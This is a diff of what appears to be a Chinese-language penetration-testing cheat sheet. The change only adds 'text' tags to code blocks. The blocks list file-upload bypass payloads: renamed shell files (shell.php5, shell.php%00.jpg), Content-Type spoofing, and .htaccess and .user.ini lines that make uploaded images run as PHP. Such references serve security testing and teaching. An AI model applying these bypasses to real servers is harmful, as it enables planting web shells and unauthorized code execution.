@@ -39,7 +39,7 @@ $IFS
 
 ### 扩展名绕过
 
-```
+```text
 shell.php
 shell.php.jpg
 shell.php5
@@ -50,7 +50,7 @@ shell.php%00.jpg
 
 ### Content-Type绕过
 
-```
+```text
 Content-Type: image/jpeg
 -> image/png, image/gif
 ```
@@ -61,20 +61,20 @@ Content-Type: image/jpeg
 
 ### 00截断
 
-```
+```text
 shell.php%00.jpg
 shell.php .jpg
 ```
 
 ### .htaccess利用
 
-```
+```text
 AddType application/x-httpd-php .jpg
 ```
 
 ### .user.ini利用
 
-```
+```text
 auto_prepend_file=shell.jpg
 ```
 
